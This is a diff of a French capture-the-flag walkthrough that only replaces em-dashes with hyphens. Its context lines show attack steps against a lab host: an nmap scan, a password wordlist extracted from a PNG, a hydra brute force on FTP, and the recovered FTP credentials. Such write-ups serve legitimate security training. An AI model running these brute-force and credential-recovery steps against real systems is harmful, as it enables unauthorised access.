@@ -43,7 +43,7 @@ Vidéo "bait" (piste sonore troll)
 
 ---
 
-## 1. Reconnaissance — scan Nmap
+## 1. Reconnaissance - scan Nmap
 
 ```bash
 nmap -sC -sV 10.10.0.6
@@ -124,7 +124,7 @@ curl -s "http://10.10.0.6/L3s_Fru1ts_s0nt_c0NNus_Gen3raL3m3nt_s0Us_l3_N0m_D3_B4N
 
 ---
 
-## 4. Analyse de l'image — extraction des identifiants FTP
+## 4. Analyse de l'image - extraction des identifiants FTP
 
 ```bash
 wget "http://10.10.0.6/L3s_Fru1ts_s0nt_c0NNus_Gen3raL3m3nt_s0Us_l3_N0m_D3_B4N4n3/Hot_Babe.png"
@@ -139,7 +139,7 @@ One of these is the password:
 <liste de mots de passe candidats...>
 ```
 
-**Explication (`strings -n 6`) :** `strings` extrait les suites de caractères imprimables d'un fichier binaire ; l'option `-n 6` impose une longueur minimale de 6 pour **filtrer le bruit** (les faux positifs aléatoires des octets de pixels). Les données (message + wordlist) étaient **concaténées à la fin du fichier**, après la fin logique du PNG (chunk `IEND`) — l'image s'affiche normalement, mais le texte reste présent dans le fichier.
+**Explication (`strings -n 6`) :** `strings` extrait les suites de caractères imprimables d'un fichier binaire ; l'option `-n 6` impose une longueur minimale de 6 pour **filtrer le bruit** (les faux positifs aléatoires des octets de pixels). Les données (message + wordlist) étaient **concaténées à la fin du fichier**, après la fin logique du PNG (chunk `IEND`) - l'image s'affiche normalement, mais le texte reste présent dans le fichier.
 
 On récupère la liste des mots de passe candidats dans un fichier :
 
@@ -165,7 +165,7 @@ hydra -l banane_celeste -P passwords.txt ftp://10.10.0.6 -V -t 8
 
 ## 6. FTP → fichier de stéganographie
 
-Connexion FTP (home du compte : `/opt/uploads`) — un seul fichier :
+Connexion FTP (home du compte : `/opt/uploads`) - un seul fichier :
 
 ```bash
 ftp 10.10.0.6            # banane_celeste / gPKTq8qo+MzagarcIxgO
@@ -177,7 +177,7 @@ Le fichier contient beaucoup de **lignes en apparence vides**, suivies d'un text
 
 ---
 
-## 7. Stéganographie par espaces blancs — décodage binaire
+## 7. Stéganographie par espaces blancs - décodage binaire
 
 ### 7.1 Mise en évidence des caractères invisibles
 
